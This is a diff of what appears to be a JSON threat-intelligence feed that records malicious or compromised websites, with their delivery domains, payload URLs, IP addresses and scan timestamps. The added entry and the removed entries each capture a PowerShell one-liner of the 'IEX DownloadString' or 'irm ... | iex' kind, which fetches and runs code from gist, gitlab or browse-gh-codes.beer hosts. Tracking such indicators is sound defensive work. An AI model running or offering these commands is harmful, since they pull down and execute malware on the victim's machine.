@@ -1,5 +1,30 @@
 [
   {
+    "UrlDomain": "www.pcupdate.click",
+    "DeliveryUrl": [
+      "gist.githubusercontent.com"
+    ],
+    "PayloadUrl": [
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1",
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoo"
+    ],
+    "IP": [
+      "216.198.79.1"
+    ],
+    "Related": [
+      {
+        "Value": "usercontent.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('https://gist[.]githubusercontent[.]com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1')\\\"\",",
+    "ResolvedDownloadUrl": [
+      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1"
+    ],
+    "ReportId": "cmxddxjeh000m0omllww979nt",
+    "ScannedAt": "2026-12-07T14:48:07.094000+00:00"
+  },
+  {
     "UrlDomain": "www.biletfit.com",
     "DeliveryUrl": [
       "woodland-furniture.com"
@@ -494,122 +519,5 @@
     ],
     "ReportId": "cmx699vbc0ay90oml3g7qsnck",
     "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
-  },
-  {
-    "UrlDomain": "stagingatria.dreamhosters.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/b8a71de1879f252b"
-    ],
-    "IP": [
-      "66.33.207.14"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-gh-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29937060",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/b8a71de1879f252b"
-    ],
-    "ReportId": "cmx696cys0awx0omlmpsn6em7",
-    "ScannedAt": "2026-12-02T15:00:37.333000+00:00"
-  },
-  {
-    "UrlDomain": "riverdogsblues.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/4f8fe70655057b65"
-    ],
-    "IP": [
-      "162.215.248.203"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/4f8fe70655057b65'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/4f8fe70655057b65"
-    ],
-    "ReportId": "cmx696byt0awm0omlf5vmiwhz",
-    "ScannedAt": "2026-12-02T15:00:36.010000+00:00"
-  },
-  {
-    "UrlDomain": "hahn-eng.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "158.106.144.74"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx695qgo0av40oml46600ztk",
-    "ScannedAt": "2026-12-02T15:00:08.178000+00:00"
-  },
-  {
-    "UrlDomain": "www.cybernet.co.tz",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "41.222.56.187"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx695m350aua0oml6iia04hf",
-    "ScannedAt": "2026-12-02T15:00:02.522000+00:00"
-  },
-  {
-    "UrlDomain": "www.yvmovepaddle.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
-    ],
-    "IP": [
-      "100.24.213.253"
-    ],
-    "Related": [],
-    "Payload": "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
-    ],
-    "ReportId": "cmx695fsj0ats0oml527ogzff",
-    "ScannedAt": "2026-12-02T14:59:54.342000+00:00"
   }
 ]
